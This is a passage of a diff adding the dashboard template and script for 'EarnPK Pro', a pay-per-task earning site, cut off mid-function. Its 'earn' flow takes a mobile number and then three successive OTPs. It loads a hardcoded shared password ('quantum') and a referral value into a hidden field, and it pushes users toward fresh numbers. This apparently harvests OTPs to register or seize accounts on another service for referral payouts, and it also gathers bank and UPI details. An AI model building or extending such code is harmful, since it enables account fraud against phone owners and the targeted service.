@@ -1,0 +1,1212 @@
+{% extends 'base.html' %}
+{% block title %}Dashboard — EarnPK Pro{% endblock %}
+{% block content %}
+
+{% if settings.announcement %}
+<div class="announcement-bar" id="annBar">
+    <i class="fas fa-bullhorn"></i>
+    <span>{{ settings.announcement }}</span>
+    <button onclick="document.getElementById('annBar').remove()"><i class="fas fa-times"></i></button>
+</div>
+{% endif %}
+
+<div class="app-layout">
+
+    <aside class="sidebar" id="sidebar">
+        <div class="sb-top">
+            <div class="logo-icon sm"><i class="fas fa-bolt"></i></div>
+            <span class="logo-text">EarnPK<span class="logo-pro">Pro</span></span>
+            <button class="sb-close-btn" onclick="closeSidebar()"><i class="fas fa-times"></i></button>
+        </div>
+        <div class="sb-user-card">
+            <div class="sb-avatar">{{ user.username[0].upper() }}</div>
+            <div class="sb-user-info">
+                <span class="sb-username">{{ user.username }}</span>
+                <span class="sb-status"><i class="fas fa-circle"></i> Active Member</span>
+            </div>
+        </div>
+        <div class="sb-balance-card">
+            <div class="sb-bal-label"><i class="fas fa-wallet"></i> Balance</div>
+            <div class="sb-bal-amount">₹<span id="sbBalance">{{ "%.2f"|format(user.balance) }}</span></div>
+            <button class="sb-withdraw-btn" onclick="goToSection('withdraw')">
+                <i class="fas fa-paper-plane"></i> Withdraw Now
+            </button>
+        </div>
+        <nav class="sb-nav">
+            <button class="sb-nav-item active" id="nav-home" onclick="goToSection('home')">
+                <i class="fas fa-home"></i><span>Home</span>
+            </button>
+            <button class="sb-nav-item" id="nav-earn" onclick="goToSection('earn')">
+                <i class="fas fa-tasks"></i><span>Earn</span>
+                <span class="nav-badge">₹{{ settings.task_reward }}</span>
+            </button>
+            <button class="sb-nav-item" id="nav-withdraw" onclick="goToSection('withdraw')">
+                <i class="fas fa-wallet"></i><span>Withdraw</span>
+            </button>
+            <button class="sb-nav-item" id="nav-history" onclick="goToSection('history')">
+                <i class="fas fa-history"></i><span>History</span>
+                <span class="nav-count" id="taskCount">{{ user.tasks_completed }}</span>
+            </button>
+        </nav>
+        <div class="sb-footer">
+            <a href="{{ url_for('logout') }}" class="sb-logout">
+                <i class="fas fa-sign-out-alt"></i> Logout
+            </a>
+        </div>
+    </aside>
+
+    <div class="sb-overlay hidden" id="sbOverlay" onclick="closeSidebar()"></div>
+
+    <div class="main-wrap">
+
+        <header class="topbar">
+            <button class="topbar-menu" onclick="openSidebar()"><i class="fas fa-bars"></i></button>
+            <div class="topbar-brand">
+                <div class="logo-icon xs"><i class="fas fa-bolt"></i></div>
+                <span id="topbarTitle">Dashboard</span>
+            </div>
+            <div class="topbar-right">
+                <button class="topbar-refresh" onclick="refreshAll()">
+                    <i class="fas fa-sync-alt" id="refreshIcon"></i>
+                </button>
+                <div class="topbar-balance-pill">
+                    <i class="fas fa-rupee-sign"></i>
+                    <span id="topBalance">{{ "%.2f"|format(user.balance) }}</span>
+                </div>
+                <div class="topbar-avatar">{{ user.username[0].upper() }}</div>
+            </div>
+        </header>
+
+        <!-- HOME SECTION -->
+        <section class="page-section active" id="sec-home">
+            <div class="page-content">
+                <div class="greeting-bar">
+                    <div>
+                        <h1 class="greeting-title" id="greetingText">Hello!</h1>
+                        <p class="greeting-sub">Welcome back, <strong>{{ user.username }}</strong></p>
+                    </div>
+                    <div class="greeting-date" id="currentDate"></div>
+                </div>
+
+                <div class="hero-balance-card">
+                    <div class="hbc-left">
+                        <div class="hbc-label">💰 Total Balance</div>
+                        <div class="hbc-amount">₹<span id="heroBalance">{{ "%.2f"|format(user.balance) }}</span></div>
+                        <div class="hbc-sub">Available for withdrawal</div>
+                        <div class="hbc-actions">
+                            <button class="hbc-btn primary" onclick="goToSection('earn')">
+                                <i class="fas fa-plus"></i> Earn More
+                            </button>
+                            <button class="hbc-btn secondary" onclick="goToSection('withdraw')">
+                                <i class="fas fa-arrow-up"></i> Withdraw
+                            </button>
+                        </div>
+                    </div>
+                    <div class="hbc-right">
+                        <div class="hbc-ring-wrap">
+                            <svg class="hbc-ring" viewBox="0 0 120 120">
+                                <circle cx="60" cy="60" r="50" fill="none" stroke="rgba(255,255,255,0.1)" stroke-width="10"/>
+                                <circle cx="60" cy="60" r="50" fill="none" stroke="rgba(255,255,255,0.8)" stroke-width="10" stroke-linecap="round" stroke-dasharray="314" stroke-dashoffset="80" transform="rotate(-90 60 60)"/>
+                            </svg>
+                            <div class="hbc-ring-inner"><i class="fas fa-rupee-sign"></i></div>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="stats-row">
+                    <div class="stat-card sc-green">
+                        <div class="sc-icon"><i class="fas fa-rupee-sign"></i></div>
+                        <div class="sc-body">
+                            <span class="sc-val">₹<span id="scTotalEarned">{{ "%.2f"|format(user.total_earned) }}</span></span>
+                            <span class="sc-label">Total Earned</span>
+                        </div>
+                    </div>
+                    <div class="stat-card sc-blue">
+                        <div class="sc-icon"><i class="fas fa-tasks"></i></div>
+                        <div class="sc-body">
+                            <span class="sc-val"><span id="scTasks">{{ user.tasks_completed }}</span></span>
+                            <span class="sc-label">Tasks Done</span>
+                        </div>
+                    </div>
+                    <div class="stat-card sc-purple">
+                        <div class="sc-icon"><i class="fas fa-fire"></i></div>
+                        <div class="sc-body">
+                            <span class="sc-val">₹{{ settings.task_reward }}</span>
+                            <span class="sc-label">Per Task</span>
+                        </div>
+                    </div>
+                    <div class="stat-card sc-orange">
+                        <div class="sc-icon"><i class="fas fa-star"></i></div>
+                        <div class="sc-body">
+                            <span class="sc-val">₹{{ settings.min_withdrawal }}</span>
+                            <span class="sc-label">Min Withdraw</span>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="progress-card">
+                    <div class="pc-header">
+                        <div class="pc-title"><i class="fas fa-bullseye"></i> Progress to Withdrawal</div>
+                        <span class="pc-amount" id="pcAmount">₹{{ "%.2f"|format(user.balance) }} / ₹{{ settings.min_withdrawal }}</span>
+                    </div>
+                    <div class="progress-bar-wrap">
+                        {% set pct = (user.balance / settings.min_withdrawal|float * 100) %}
+                        {% if pct > 100 %}{% set pct = 100 %}{% endif %}
+                        <div class="progress-bar-fill" id="progressFill" style="width:{{ pct }}%"></div>
+                    </div>
+                    <div class="pc-footer">
+                        <span id="pcMsg">
+                            {% if user.balance >= settings.min_withdrawal|float %}
+                                🎉 You can withdraw now!
+                            {% else %}
+                                Keep completing tasks to reach ₹{{ settings.min_withdrawal }}
+                            {% endif %}
+                        </span>
+                        {% if user.balance >= settings.min_withdrawal|float %}
+                        <button class="pc-btn" onclick="goToSection('withdraw')">Withdraw Now</button>
+                        {% endif %}
+                    </div>
+                </div>
+
+                <div class="section-title-row">
+                    <h3><i class="fas fa-bolt"></i> Quick Actions</h3>
+                </div>
+                <div class="quick-grid">
+                    <button class="qb-card" onclick="goToSection('earn')">
+                        <div class="qb-icon green"><i class="fas fa-play-circle"></i></div>
+                        <span class="qb-label">Start Task</span>
+                        <span class="qb-sub">Earn ₹{{ settings.task_reward }}</span>
+                    </button>
+                    <button class="qb-card" onclick="goToSection('withdraw')">
+                        <div class="qb-icon blue"><i class="fas fa-money-bill-wave"></i></div>
+                        <span class="qb-label">Withdraw</span>
+                        <span class="qb-sub">Transfer funds</span>
+                    </button>
+                    <button class="qb-card" onclick="goToSection('history')">
+                        <div class="qb-icon purple"><i class="fas fa-history"></i></div>
+                        <span class="qb-label">History</span>
+                        <span class="qb-sub">View tasks</span>
+                    </button>
+                    <button class="qb-card" onclick="refreshAll()">
+                        <div class="qb-icon orange"><i class="fas fa-sync-alt"></i></div>
+                        <span class="qb-label">Refresh</span>
+                        <span class="qb-sub">Update data</span>
+                    </button>
+                </div>
+
+                <div class="section-title-row">
+                    <h3><i class="fas fa-clock"></i> Recent Activity</h3>
+                    <button class="see-all-btn" onclick="goToSection('history')">View All <i class="fas fa-arrow-right"></i></button>
+                </div>
+
+                <div class="activity-list" id="recentActivity">
+                    {% if tasks %}
+                        {% for task in tasks[:5] %}
+                        <div class="activity-item">
+                            <div class="ai-icon completed"><i class="fas fa-check"></i></div>
+                            <div class="ai-info">
+                                <span class="ai-title"><i class="fas fa-mobile-alt"></i> {{ task.mobile }}</span>
+                                <span class="ai-time"><i class="fas fa-clock"></i> {% if task.created_at %}{{ task.created_at.strftime('%d %b %Y %H:%M') }}{% else %}N/A{% endif %}</span>
+                            </div>
+                            <div class="ai-right">
+                                <span class="ai-amount completed">+₹{{ "%.0f"|format(task.earned) }}</span>
+                                <span class="ai-badge completed">Completed</span>
+                            </div>
+                        </div>
+                        {% endfor %}
+                    {% else %}
+                        <div class="empty-state">
+                            <div class="es-icon"><i class="fas fa-tasks"></i></div>
+                            <h4>No tasks yet</h4>
+                            <p>Complete your first task and earn ₹{{ settings.task_reward }} instantly!</p>
+                            <button class="btn-main sm" onclick="goToSection('earn')"><i class="fas fa-play"></i> Start Earning</button>
+                        </div>
+                    {% endif %}
+                </div>
+
+                <div class="tips-card">
+                    <div class="tips-header"><i class="fas fa-lightbulb"></i> <strong>💡 Pro Tips</strong></div>
+                    <div class="tips-list">
+                        <div class="tip-item"><i class="fas fa-check-circle"></i> Complete tasks daily to maximize earnings</div>
+                        <div class="tip-item"><i class="fas fa-check-circle"></i> Withdraw once you reach ₹{{ settings.min_withdrawal }}</div>
+                        <div class="tip-item"><i class="fas fa-check-circle"></i> Keep your bank details updated</div>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <!-- EARN SECTION -->
+        <section class="page-section" id="sec-earn">
+            <div class="page-content">
+                <div class="section-header">
+                    <h2><i class="fas fa-tasks"></i> Earn Money</h2>
+                    <p>Complete all steps to earn ₹{{ settings.task_reward }}</p>
+                </div>
+
+                <div class="earn-banner">
+                    <div class="eb-left">
+                        <div class="eb-reward">₹{{ settings.task_reward }}</div>
+                        <div class="eb-desc">Per task reward</div>
+                    </div>
+                    <div class="eb-steps">
+                        <div class="eb-step"><span>1</span> Mobile</div>
+                        <i class="fas fa-chevron-right"></i>
+                        <div class="eb-step"><span>2</span> Verify</div>
+                        <i class="fas fa-chevron-right"></i>
+                        <div class="eb-step"><span>3</span> Secure</div>
+                        <i class="fas fa-chevron-right"></i>
+                        <div class="eb-step"><span>4</span> Earn!</div>
+                    </div>
+                </div>
+
+                <!-- STEP 1 -->
+                <div class="task-card active" id="tc1">
+                    <div class="tc-header">
+                        <div class="tc-step-badge active" id="tcb1"><i class="fas fa-mobile-alt"></i></div>
+                        <div class="tc-title-wrap">
+                            <h3>Step 1: Enter Mobile Number</h3>
+                            <p>We will send an OTP to verify</p>
+                        </div>
+                        <div class="tc-status" id="tc1Status"></div>
+                    </div>
+                    <div class="tc-body">
+                        <div class="field-group">
+                            <label class="field-label">Mobile Number</label>
+                            <div class="mobile-input-wrap">
+                                <div class="mobile-prefix">+91</div>
+                                <input type="tel" id="mobileInput" class="field-input mobile" placeholder="10-digit number" maxlength="10" oninput="this.value=this.value.replace(/\D/g,'')">
+                            </div>
+                        </div>
+                        <button class="btn-main" id="sendOTPBtn" onclick="doSendOTP()">
+                            <i class="fas fa-paper-plane"></i> Send OTP
+                        </button>
+                        <div id="otp1Timer" class="otp-timer hidden">
+                            <i class="fas fa-clock"></i> Resend OTP in <span id="timer1">30</span>s
+                        </div>
+                    </div>
+                </div>
+
+                <!-- STEP 2 -->
+                <div class="task-card locked" id="tc2">
+                    <div class="tc-header">
+                        <div class="tc-step-badge" id="tcb2"><i class="fas fa-shield-alt"></i></div>
+                        <div class="tc-title-wrap">
+                            <h3>Step 2: Verify Account</h3>
+                            <p id="step2Desc">Enter the OTP received on your mobile</p>
+                        </div>
+                        <div class="tc-status" id="tc2Status"></div>
+                    </div>
+                    <div class="tc-body">
+                        <div class="field-group">
+                            <label class="field-label">OTP Code</label>
+                            <div class="field-wrap">
+                                <i class="fas fa-key field-icon"></i>
+                                <input type="number" id="otpInput" class="field-input" placeholder="Enter OTP" maxlength="6">
+                            </div>
+                        </div>
+                        <input type="hidden" id="taskPassword" value="">
+                        <input type="hidden" id="isAlreadyReg" value="false">
+                        <button class="btn-main green" id="verifyOTPBtn" onclick="doVerifyOTP()">
+                            <i class="fas fa-check-circle"></i> Verify Account
+                        </button>
+                    </div>
+                </div>
+
+                <!-- STEP 3 -->
+                <div class="task-card locked" id="tc3">
+                    <div class="tc-header">
+                        <div class="tc-step-badge" id="tcb3"><i class="fas fa-lock"></i></div>
+                        <div class="tc-title-wrap">
+                            <h3>Step 3: Secure Your Account</h3>
+                            <p>Enter the next OTP to secure your account</p>
+                        </div>
+                        <div class="tc-status" id="tc3Status"></div>
+                    </div>
+                    <div class="tc-body">
+                        <div id="step3Send">
+                            <div class="earn-ready-card">
+                                <div class="erc-icon"><i class="fas fa-shield-alt"></i></div>
+                                <div class="erc-text">
+                                    <strong>🔒 Account Security</strong>
+                                    <span>Get OTP to secure your account</span>
+                                </div>
+                            </div>
+                            <button class="btn-main" id="sendStep3OTPBtn" onclick="doSendStep3OTP()">
+                                <i class="fas fa-paper-plane"></i> Get Security OTP
+                            </button>
+                            <div id="otp3Timer" class="otp-timer hidden">
+                                <i class="fas fa-clock"></i> Resend in <span id="timer3">60</span>s
+                            </div>
+                        </div>
+
+                        <div id="step3Verify" class="hidden">
+                            <div class="field-group">
+                                <label class="field-label">Security OTP</label>
+                                <div class="field-wrap">
+                                    <i class="fas fa-key field-icon"></i>
+                                    <input type="number" id="step3OTPInput" class="field-input" placeholder="Enter security OTP" maxlength="6">
+                                </div>
+                            </div>
+                            <button class="btn-main green" id="verifyStep3Btn" onclick="doVerifyStep3()">
+                                <i class="fas fa-check-circle"></i> Secure Account
+                            </button>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- STEP 4 -->
+                <div class="task-card locked" id="tc4">
+                    <div class="tc-header">
+                        <div class="tc-step-badge" id="tcb4"><i class="fas fa-rupee-sign"></i></div>
+                        <div class="tc-title-wrap">
+                            <h3>Step 4: Claim Your Reward</h3>
+                            <p>Final OTP to claim ₹{{ settings.task_reward }}</p>
+                        </div>
+                        <div class="tc-status" id="tc4Status"></div>
+                    </div>
+                    <div class="tc-body">
+                        <div id="step4Send">
+                            <div class="earn-ready-card">
+                                <div class="erc-icon"><i class="fas fa-gift"></i></div>
+                                <div class="erc-text">
+                                    <strong>🎁 Almost There!</strong>
+                                    <span>Get final OTP to claim ₹{{ settings.task_reward }}</span>
+                                </div>
+                            </div>
+                            <button class="btn-main" id="sendStep4OTPBtn" onclick="doSendStep4OTP()">
+                                <i class="fas fa-paper-plane"></i> Get Final OTP
+                            </button>
+                            <div id="otp4Timer" class="otp-timer hidden">
+                                <i class="fas fa-clock"></i> Resend in <span id="timer4">60</span>s
+                            </div>
+                        </div>
+
+                        <div id="step4Verify" class="hidden">
+                            <div class="field-group">
+                                <label class="field-label">Final OTP</label>
+                                <div class="field-wrap">
+                                    <i class="fas fa-key field-icon"></i>
+                                    <input type="number" id="step4OTPInput" class="field-input" placeholder="Enter final OTP" maxlength="6">
+                                </div>
+                            </div>
+                            <button class="btn-main" id="claimBtn" onclick="doClaimReward()">
+                                <i class="fas fa-rupee-sign"></i> Claim ₹{{ settings.task_reward }}
+                            </button>
+                        </div>
+                    </div>
+                </div>
+
+                <div id="newTaskBtn" class="hidden">
+                    <button class="btn-new-task" onclick="resetTaskFlow()">
+                        <i class="fas fa-plus-circle"></i> Start New Task — Earn Another ₹{{ settings.task_reward }}
+                    </button>
+                </div>
+            </div>
+        </section>
+
+        <!-- WITHDRAW SECTION -->
+        <section class="page-section" id="sec-withdraw">
+            <div class="page-content">
+                <div class="section-header">
+                    <h2><i class="fas fa-wallet"></i> Withdraw Funds</h2>
+                    <p>Transfer earnings to UPI or Bank Account</p>
+                </div>
+
+                <div class="withdraw-balance-card">
+                    <div class="wbc-top">
+                        <div class="wbc-label">💰 Available Balance</div>
+                        <div class="wbc-amount">₹<span id="wBalance">{{ "%.2f"|format(user.balance) }}</span></div>
+                    </div>
+                    <div class="wbc-stats">
+                        <div class="wbc-stat">
+                            <span class="wbc-stat-val">₹<span id="wTotalEarned">{{ "%.2f"|format(user.total_earned) }}</span></span>
+                            <span class="wbc-stat-label">Total Earned</span>
+                        </div>
+                        <div class="wbc-stat-div"></div>
+                        <div class="wbc-stat">
+                            <span class="wbc-stat-val"><span id="wTasks">{{ user.tasks_completed }}</span></span>
+                            <span class="wbc-stat-label">Tasks Done</span>
+                        </div>
+                        <div class="wbc-stat-div"></div>
+                        <div class="wbc-stat">
+                            <span class="wbc-stat-val">₹{{ settings.min_withdrawal }}</span>
+                            <span class="wbc-stat-label">Min Withdraw</span>
+                        </div>
+                    </div>
+                </div>
+
+                {% set min_wd = settings.min_withdrawal|float %}
+                {% if user.balance < min_wd %}
+                <div class="withdraw-notice">
+                    <div class="wn-icon"><i class="fas fa-exclamation-triangle"></i></div>
+                    <div class="wn-content">
+                        <strong>Insufficient Balance</strong>
+                        <p>You need ₹{{ "%.2f"|format(min_wd - user.balance) }} more to withdraw.</p>
+                    </div>
+                    <button class="wn-btn" onclick="goToSection('earn')"><i class="fas fa-tasks"></i> Earn More</button>
+                </div>
+                {% endif %}
+
+                <div class="withdraw-form-card{% if user.balance < min_wd %} disabled-card{% endif %}">
+                    <h3><i class="fas fa-paper-plane"></i> Request Withdrawal</h3>
+                    <div class="field-group">
+                        <label class="field-label">Amount (₹)</label>
+                        <div class="field-wrap">
+                            <i class="fas fa-rupee-sign field-icon"></i>
+                            <input type="number" id="wAmount" class="field-input" placeholder="Min ₹{{ settings.min_withdrawal }}" {% if user.balance < min_wd %}disabled{% endif %}>
+                        </div>
+                    </div>
+                    <div class="amount-shortcuts">
+                        <span class="as-label">Quick:</span>
+                        <button class="amt-chip" onclick="setWAmount(120)">₹120</button>
+                        <button class="amt-chip" onclick="setWAmount(200)">₹200</button>
+                        <button class="amt-chip" onclick="setWAmount(500)">₹500</button>
+                        <button class="amt-chip" onclick="setWAmount({{ user.balance|int }})">Max</button>
+                    </div>
+                    <div class="method-tabs">
+                        <button class="method-tab active" id="tab-upi" onclick="switchMethod('upi')">
+                            <i class="fas fa-mobile-alt"></i> UPI
+                        </button>
+                        <button class="method-tab" id="tab-bank" onclick="switchMethod('bank')">
+                            <i class="fas fa-university"></i> Bank
+                        </button>
+                    </div>
+                    <div id="upiForm" class="method-form">
+                        <div class="method-form-inner">
+                            <div class="method-icon-big upi"><i class="fas fa-mobile-alt"></i></div>
+                            <div class="field-group">
+                                <label class="field-label">UPI ID</label>
+                                <div class="field-wrap">
+                                    <i class="fas fa-at field-icon"></i>
+                                    <input type="text" id="upiId" class="field-input" placeholder="name@upi or mobile@paytm">
+                                </div>
+                            </div>
+                            <div class="field-group">
+                                <label class="field-label">Account Holder Name</label>
+                                <div class="field-wrap">
+                                    <i class="fas fa-user field-icon"></i>
+                                    <input type="text" id="upiName" class="field-input" placeholder="Your full name">
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+                    <div id="bankForm" class="method-form hidden">
+                        <div class="method-form-inner">
+                            <div class="method-icon-big bank"><i class="fas fa-university"></i></div>
+                            <div class="fields-grid two-col">
+                                <div class="field-group">
+                                    <label class="field-label">Holder Name</label>
+                                    <div class="field-wrap">
+                                        <i class="fas fa-user field-icon"></i>
+                                        <input type="text" id="bankHolder" class="field-input" placeholder="Name as per bank">
+                                    </div>
+                                </div>
+                                <div class="field-group">
+                                    <label class="field-label">Bank Name</label>
+                                    <div class="field-wrap">
+                                        <i class="fas fa-university field-icon"></i>
+                                        <input type="text" id="bankName" class="field-input" placeholder="SBI, HDFC...">
+                                    </div>
+                                </div>
+                                <div class="field-group">
+                                    <label class="field-label">Account Number</label>
+                                    <div class="field-wrap">
+                                        <i class="fas fa-hashtag field-icon"></i>
+                                        <input type="text" id="bankAcc" class="field-input" placeholder="Account number">
+                                    </div>
+                                </div>
+                                <div class="field-group">
+                                    <label class="field-label">IFSC Code</label>
+                                    <div class="field-wrap">
+                                        <i class="fas fa-code field-icon"></i>
+                                        <input type="text" id="bankIfsc" class="field-input" placeholder="SBIN0001234" oninput="this.value=this.value.toUpperCase()">
+                                    </div>
+                                </div>
+                                <div class="field-group full-col">
+                                    <label class="field-label">Mobile Number</label>
+                                    <div class="field-wrap">
+                                        <i class="fas fa-mobile-alt field-icon"></i>
+                                        <input type="tel" id="bankMobile" class="field-input" placeholder="Registered mobile">
+                                    </div>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+                    <button class="btn-main" id="withdrawBtn" onclick="doWithdraw()" {% if user.balance < min_wd %}disabled{% endif %}>
+                        <i class="fas fa-paper-plane"></i> Submit Withdrawal
+                    </button>
+                    <div class="withdraw-info-grid">
+                        <div class="wi-item"><i class="fas fa-clock"></i><span>Processing 24-48 hours</span></div>
+                        <div class="wi-item"><i class="fas fa-shield-alt"></i><span>100% Secure</span></div>
+                        <div class="wi-item"><i class="fas fa-rupee-sign"></i><span>Min ₹{{ settings.min_withdrawal }}</span></div>
+                        <div class="wi-item"><i class="fas fa-ban"></i><span>Zero Fees</span></div>
+                    </div>
+                </div>
+
+                {% if withdrawals %}
+                <div class="section-title-row" style="margin-top:28px">
+                    <h3><i class="fas fa-history"></i> Withdrawal History</h3>
+                </div>
+                <div class="wd-history-list">
+                    {% for w in withdrawals %}
+                    <div class="wd-item">
+                        <div class="wd-icon {{ w.status }}">
+                            {% if w.status == 'approved' %}<i class="fas fa-check"></i>
+                            {% elif w.status == 'rejected' %}<i class="fas fa-times"></i>
+                            {% else %}<i class="fas fa-clock"></i>{% endif %}
+                        </div>
+                        <div class="wd-info">
+                            <span class="wd-method">
+                                {% if w.method == 'upi' %}<i class="fas fa-mobile-alt"></i> UPI{% else %}<i class="fas fa-university"></i> Bank{% endif %}
+                            </span>
+                            <span class="wd-date">{% if w.created_at %}{{ w.created_at.strftime('%d %b %Y %H:%M') }}{% else %}N/A{% endif %}</span>
+                        </div>
+                        <div class="wd-right">
+                            <span class="wd-amount">₹{{ "%.0f"|format(w.amount) }}</span>
+                            <span class="wd-badge {{ w.status }}">{{ w.status.title() }}</span>
+                        </div>
+                    </div>
+                    {% endfor %}
+                </div>
+                {% endif %}
+            </div>
+        </section>
+
+        <!-- HISTORY SECTION -->
+        <section class="page-section" id="sec-history">
+            <div class="page-content">
+                <div class="section-header">
+                    <h2><i class="fas fa-history"></i> Task History</h2>
+                    <p>All your completed tasks and earnings</p>
+                </div>
+                <div class="history-summary">
+                    <div class="hs-item">
+                        <span class="hs-val">{{ user.tasks_completed }}</span>
+                        <span class="hs-label">Total Tasks</span>
+                    </div>
+                    <div class="hs-div"></div>
+                    <div class="hs-item">
+                        <span class="hs-val">₹{{ "%.2f"|format(user.total_earned) }}</span>
+                        <span class="hs-label">Total Earned</span>
+                    </div>
+                    <div class="hs-div"></div>
+                    <div class="hs-item">
+                        <span class="hs-val green">{{ tasks|length }}</span>
+                        <span class="hs-label">Completed</span>
+                    </div>
+                </div>
+                <div class="history-list" id="historyList">
+                    {% if tasks %}
+                        {% for task in tasks %}
+                        <div class="history-item">
+                            <div class="hi-left">
+                                <div class="hi-icon completed"><i class="fas fa-check"></i></div>
+                                <div class="hi-info">
+                                    <span class="hi-title"><i class="fas fa-mobile-alt"></i> {{ task.mobile }}</span>
+                                    <span class="hi-meta">
+                                        <i class="fas fa-calendar-alt"></i>
+                                        {% if task.created_at %}{{ task.created_at.strftime('%d %b %Y %H:%M') }}{% else %}N/A{% endif %}
+                                        &nbsp;•&nbsp; Task #{{ loop.index }}
+                                    </span>
+                                </div>
+                            </div>
+                            <div class="hi-right">
+                                <span class="hi-earn completed">+₹{{ "%.0f"|format(task.earned) }}</span>
+                                <span class="hi-badge completed"><i class="fas fa-check-circle"></i> Completed</span>
+                            </div>
+                        </div>
+                        {% endfor %}
+                    {% else %}
+                        <div class="empty-state">
+                            <div class="es-icon"><i class="fas fa-clipboard-list"></i></div>
+                            <h4>No tasks yet</h4>
+                            <p>Start your first task to earn money!</p>
+                            <button class="btn-main sm" onclick="goToSection('earn')"><i class="fas fa-play"></i> Start Now</button>
+                        </div>
+                    {% endif %}
+                </div>
+            </div>
+        </section>
+
+    </div>
+</div>
+
+<!-- Attention Popup -->
+<div id="attentionModal" class="attention-overlay hidden">
+    <div class="attention-box">
+        <div class="att-icon"><i class="fas fa-exclamation-triangle"></i></div>
+        <h3>⚠️ Attention!</h3>
+        <p>This mobile number has already been used in our system.</p>
+        <p class="att-sub">Please use a <strong>different mobile number</strong> to complete this task.</p>
+        <div class="att-number" id="attNumber"></div>
+        <button class="att-btn" onclick="closeAttention()">
+            <i class="fas fa-arrow-left"></i> Use Different Number
+        </button>
+    </div>
+</div>
+
+{% endblock %}
+
+{% block scripts %}
+<script>
+// ════════════════════════════════════════════════════════
+// STATE
+// ════════════════════════════════════════════════════════
+var currentMobile = '';
+var currentPassword = 'quantum';
+var taskConfig = {};
+var currentMethod = 'upi';
+
+document.addEventListener('DOMContentLoaded', function() {
+    setGreeting();
+    setDate();
+    loadTaskConfig();
+});
+
+function setGreeting() {
+    var h = new Date().getHours();
+    var g = h < 12 ? 'Good Morning ☀️' : h < 17 ? 'Good Afternoon 🌤️' : h < 21 ? 'Good Evening 🌙' : 'Good Night 🌟';
+    var el = document.getElementById('greetingText');
+    if (el) el.textContent = g;
+}
+
+function setDate() {
+    var el = document.getElementById('currentDate');
+    if (!el) return;
+    el.textContent = new Date().toLocaleDateString('en-IN', { weekday: 'long', year: 'numeric', month: 'long', day: 'numeric' });
+}
+
+async function loadTaskConfig() {
+    try {
+        var res = await fetch('/api/get_task_config');
+        var data = await res.json();
+        taskConfig = data;
+        currentPassword = data.password || 'quantum';
+        var pf = document.getElementById('taskPassword');
+        if (pf) pf.value = currentPassword;
+    } catch(e) {
+        currentPassword = 'quantum';
+        taskConfig = { password: 'quantum', referral: '' };
+    }
+}
+
+function goToSection(name) {
+    document.querySelectorAll('.page-section').forEach(function(s) { s.classList.remove('active'); });
+    document.querySelectorAll('.sb-nav-item').forEach(function(n) { n.classList.remove('active'); });
+    var sec = document.getElementById('sec-' + name);
+    if (sec) sec.classList.add('active');
+    var nav = document.getElementById('nav-' + name);
+    if (nav) nav.classList.add('active');
+    var titles = {home: 'Dashboard', earn: 'Earn Money', withdraw: 'Withdraw', history: 'History'};
+    var tb = document.getElementById('topbarTitle');
+    if (tb) tb.textContent = titles[name] || name;
+    closeSidebar();
+    window.scrollTo(0, 0);
+}
+
+function openSidebar() {
+    document.getElementById('sidebar').classList.add('open');
+    document.getElementById('sbOverlay').classList.remove('hidden');
+    document.body.style.overflow = 'hidden';
+}
+function closeSidebar() {
+    document.getElementById('sidebar').classList.remove('open');
+    document.getElementById('sbOverlay').classList.add('hidden');
+    document.body.style.overflow = '';
+}
+
+function showAttention(mobile) {
+    document.getElementById('attNumber').textContent = '+91 ' + mobile;
+    document.getElementById('attentionModal').classList.remove('hidden');
+}
+function closeAttention() {
+    document.getElementById('attentionModal').classList.add('hidden');
+    document.getElementById('mobileInput').value = '';
+    currentMobile = '';
+}
+
+async function refreshAll() {
+    var icon = document.getElementById('refreshIcon');
+    if (icon) icon.classList.add('fa-spin');
+    try {
+        var res = await fetch('/dashboard_data');
+        var data = await res.json();
+        if (!data.success) throw new Error('fail');
+        var b = parseFloat(data.balance) || 0;
+        var e = parseFloat(data.total_earned) || 0;
+        var t = parseInt(data.tasks_completed) || 0;
+        var map = {
+            heroBalance: b.toFixed(2), sbBalance: b.toFixed(2),
+            topBalance: b.toFixed(2), wBalance: b.toFixed(2),
+            scTotalEarned: e.toFixed(2), wTotalEarned: e.toFixed(2),
+            scTasks: t, wTasks: t, taskCount: t
+        };
+        Object.keys(map).forEach(function(id) {
+            var el = document.getElementById(id);
+            if (el) el.textContent = map[id];
+        });
+        showToast('Data refreshed!', 'success');
+    } catch(e) {
+        showToast('Failed to refresh. Try again.', 'error');
+    }
+    setTimeout(function() { if (icon) icon.classList.remove('fa-spin'); }, 1000);
+}
+
+function unlockStep(n) {
+    var card = document.getElementById('tc' + n);
+    if (!card) return;
+    card.classList.remove('locked');
+    card.classList.add('active');
+    setTimeout(function() { card.scrollIntoView({behavior:'smooth', block:'start'}); }, 150);
+}
+
+function markStepDone(n, msg) {
+    msg = msg || 'Done';
+    var st = document.getElementById('tc' + n + 'Status');
+    if (st) st.innerHTML = '<span class="tc-done"><i class="fas fa-check-circle"></i> ' + msg + '</span>';
+    var badge = document.getElementById('tcb' + n);
+    if (badge) badge.classList.add('done');
+}
+
+// ════════════════════════════════════════════════════════
+// TIMER FOR OTP RESEND
+// ════════════════════════════════════════════════════════
+function startTimer(timerId, btnId, seconds) {
+    var timerEl = document.getElementById('otp' + timerId + 'Timer');
+    var numEl = document.getElementById('timer' + timerId);
+    var btn = document.getElementById(btnId);
+    
+    if (!timerEl || !numEl || !btn) return;
+    
+    timerEl.classList.remove('hidden');
+    btn.disabled = true;
+    btn.style.opacity = '0.5';
+    
+    var count = seconds;
+    numEl.textContent = count;
+    
+    var interval = setInterval(function() {
+        count--;
+        numEl.textContent = count;
+        if (count <= 0) {
+            clearInterval(interval);
+            timerEl.classList.add('hidden');
+            btn.disabled = false;
+            btn.style.opacity = '1';
+        }
+    }, 1000);
+}
+
+// ════════════════════════════════════════════════════════
+// AUTO-RETRY OTP SENDING (60s wait if fails)
+// ════════════════════════════════════════════════════════
+async function sendOTPWithRetry(endpoint, btnId, timerId, statusMsg) {
+    try {
+        var res = await fetch(endpoint, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({mobile: currentMobile})
+        });
+        var data = await res.json();
+        
+        if (data.res == 1 || data.res === '1') {
+            showToast(statusMsg, 'success', '📱 OTP Sent!');
+            startTimer(timerId, btnId, 60);
+            return true;
+        } else {
+            // OTP send failed - wait 60s and retry
